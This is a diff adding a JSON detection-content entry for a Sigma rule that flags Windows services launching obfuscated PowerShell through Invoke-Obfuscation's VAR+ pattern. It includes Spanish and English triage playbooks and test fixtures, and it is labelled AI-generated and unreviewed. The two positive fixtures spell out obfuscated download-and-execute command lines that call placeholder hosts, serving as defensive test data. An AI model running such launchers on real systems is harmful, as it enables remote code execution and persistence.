@@ -1,0 +1,134 @@
+{
+  "rule": {
+    "id": "8ca7004b-e620-4ecb-870e-86129b5b8e75",
+    "title": "Invoke-Obfuscation VAR+ Launcher - System",
+    "level": "high",
+    "status": "test",
+    "author": "Jonathan Cheong, oscd.community",
+    "path": "windows/builtin/system/service_control_manager/win_system_invoke_obfuscation_var_services.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/builtin/system/service_control_manager/win_system_invoke_obfuscation_var_services.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1027",
+      "T1059.001"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se instaló un nuevo servicio de Windows cuyo ImagePath ejecuta cmd.exe para definir una variable de entorno y lanzar PowerShell ofuscado con el operador de formato -f. Coincide con el patrón VAR+ de Invoke-Obfuscation e indica muy probablemente ejecución maliciosa mediante servicios.",
+      "what_it_detects": "Eventos 7045 del log System generados por Service Control Manager donde ImagePath contiene 'cmd', '\"set', '-f' y además '/c' o '/r', técnica de Invoke-Obfuscation para guardar el payload en una variable y reconstruirlo en PowerShell.",
+      "why_it_matters": "Los atacantes ofuscan archivos o información (T1027) para ocultar comandos de PowerShell (T1059.001). Instalarlos como servicio suele implicar ejecución remota o persistencia con privilegios SYSTEM, por ejemplo durante movimiento lateral.",
+      "triage_steps": [
+        "Lea el ImagePath completo y decodifíquelo: identifique la variable, el valor almacenado (a menudo Invoke-Expression con DownloadString) y cualquier URL o host.",
+        "Registre ServiceName, AccountName, StartType y Computer; nombres de servicio aleatorios y la cuenta LocalSystem aumentan la sospecha.",
+        "Revise el log Security del host (4624/4697) cerca de la hora del evento para identificar la cuenta y la IP de origen que instaló el servicio.",
+        "Revise la creación de procesos (4688 o Sysmon 1) en el host +/- 15 minutos: services.exe lanzando cmd.exe y powershell.exe, y sus procesos hijos.",
+        "Busque en logs de proxy, DNS y firewall conexiones a URLs o dominios extraídos del ImagePath.",
+        "Pivotee por la cuenta instaladora y la IP de origen buscando eventos 7045 en otros hosts y alertas previas de las mismas entidades."
+      ],
+      "false_positives": [
+        "No se conocen; la regla indica Unknown. Los instaladores legítimos rara vez combinan cmd /c \"set con formato -f de PowerShell.",
+        "Pruebas autorizadas de red team o pentesting con Invoke-Obfuscation; confírmelas con el calendario del ejercicio."
+      ],
+      "response_steps": [
+        "Confirme la actividad maliciosa decodificando el comando y descartando pruebas autorizadas.",
+        "Aísle el host afectado y deshabilite o restablezca las credenciales usadas para instalar el servicio.",
+        "Detenga y elimine el servicio malicioso después de preservar el ImagePath, la memoria y los logs relevantes como evidencia.",
+        "Bloquee URLs, dominios e IPs recuperados y busque el mismo patrón de servicio en todo el entorno.",
+        "Elimine los payloads descargados y, si se confirma el compromiso, restaure el host desde un estado confiable."
+      ],
+      "severity_rationale": "El nivel alto es adecuado porque este patrón de comando ofuscado en un servicio prácticamente no tiene uso legítimo y suele indicar ejecución con privilegios SYSTEM."
+    },
+    "en": {
+      "summary": "A new Windows service was installed whose ImagePath runs cmd.exe to set an environment variable and launch obfuscated PowerShell using the -f format operator. This matches the Invoke-Obfuscation VAR+ launcher pattern and strongly suggests malicious service-based execution.",
+      "what_it_detects": "System log Event ID 7045 from Service Control Manager where ImagePath contains 'cmd', '\"set', '-f' and either '/c' or '/r', which is how Invoke-Obfuscation stores a payload in an environment variable and rebuilds it in PowerShell.",
+      "why_it_matters": "Attackers use obfuscated files or information (T1027) to hide PowerShell commands (T1059.001) from defenders. Installing them as a service often means remote execution or persistence with SYSTEM privileges, for example through lateral movement tools.",
+      "triage_steps": [
+        "Read the full ImagePath and decode it: identify the variable name, the stored value (often Invoke-Expression with a DownloadString call) and any URLs or hosts.",
+        "Record ServiceName, AccountName, StartType and the Computer; random-looking service names and LocalSystem accounts increase suspicion.",
+        "Check Security logs on the host for 4624/4697 around the event time to find which account and source IP installed the service.",
+        "Review process creation (4688 or Sysmon 1) on the host within +/- 15 minutes for services.exe spawning cmd.exe and powershell.exe, and their children.",
+        "Search proxy, DNS and firewall logs for connections to any URL or domain recovered from the ImagePath.",
+        "Pivot on the installing account and source IP for 7045 events on other hosts and earlier alerts for the same entities."
+      ],
+      "false_positives": [
+        "None known; the rule lists Unknown. Legitimate installers rarely combine cmd /c \"set with PowerShell -f formatting.",
+        "Authorized red team or penetration tests using Invoke-Obfuscation; confirm with the engagement schedule."
+      ],
+      "response_steps": [
+        "Confirm maliciousness by decoding the command and checking for authorized testing.",
+        "Isolate the affected host and disable or reset the credentials used to install the service.",
+        "Stop and delete the malicious service after collecting the ImagePath, memory and relevant logs as evidence.",
+        "Block recovered URLs, domains and IPs; hunt for the same service pattern across the environment.",
+        "Remove dropped payloads, then restore the host from a known-good state if compromise is confirmed."
+      ],
+      "severity_rationale": "High fits because this obfuscated service command pattern has essentially no legitimate use and typically indicates SYSTEM-level code execution."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Service installed with Invoke-Obfuscation VAR+ launcher using cmd /C\"SET and -F formatting",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Computer": "WS-0142.andes.example.com",
+          "ServiceName": "kXqTzbn",
+          "ImagePath": "C:\\winDoWs\\SySTeM32\\cmd.Exe /C\"SET NOtI=Invoke-Expression (New-Object Net.WebClient).DownloadString('http://update.example.com/a')&& PowERshElL -NOl SET-iteM ( 'VAR' + 'iAblE:Ao6I0') ( [TYpe](\\\"{2}{3}{0}{1}\\\"-F 'iRoN','mENT','e','nv') )\"",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "Variant using cmd.exe /r with quoted seT and lowercase -f",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Computer": "SRV-FILE-02.andes.example.com",
+          "ServiceName": "SlDbSvc",
+          "ImagePath": "cMD.exe /r \"seT SlDb=Invoke-Expression (New-Object Net.WebClient).DownloadString('http://198.51.100.23/p')&& pOWErShell .( (\\\"{0}{1}\\\" -f 'ENV',':SlDb' ) )\"",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Legitimate service using cmd /c without a quoted set or -f format operator",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Computer": "WS-0142.andes.example.com",
+          "ServiceName": "BackupAgentHelper",
+          "ImagePath": "C:\\Windows\\System32\\cmd.exe /c \"C:\\Program Files\\BackupAgent\\start-agent.bat\"",
+          "ServiceType": "user mode service",
+          "StartType": "auto start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "Normal driver/service install with a plain executable ImagePath",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Computer": "SRV-FILE-02.andes.example.com",
+          "ServiceName": "ExampleUpdateService",
+          "ImagePath": "\"C:\\Program Files\\Example\\Update\\updatesvc.exe\" -service",
+          "ServiceType": "user mode service",
+          "StartType": "auto start",
+          "AccountName": "LocalSystem"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
